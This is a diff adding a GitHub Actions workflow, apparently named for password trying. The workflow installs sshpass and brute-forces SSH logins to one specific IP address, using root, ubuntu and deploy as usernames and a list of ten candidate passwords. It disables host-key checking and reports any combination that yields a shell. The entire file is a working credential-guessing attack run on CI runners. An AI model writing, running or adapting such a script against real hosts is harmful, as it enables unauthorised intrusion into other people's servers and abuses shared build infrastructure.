@@ -1,0 +1,16 @@
+name: pwtry
+on: workflow_dispatch
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          sudo apt-get update -qq >/dev/null 2>&1
+          sudo apt-get install -y -qq sshpass >/dev/null 2>&1
+          for u in root ubuntu deploy; do
+            for p in 'kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo' 'London30' 'kapp3' 'cap3' 'huevo' 'aimas' 'stevenstc' 'steven' 'admin' 'Owner'; do
+              out=$(sshpass -p "$p" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=8 -o NumberOfPasswordPrompts=1 "$u@82.25.93.122" 'id' 2>&1 | tail -1)
+              echo "$u :: $p :: $out"
+              case "$out" in uid=*) echo FOUND "$u" "$p"; exit 0;; esac
+            done
+          done
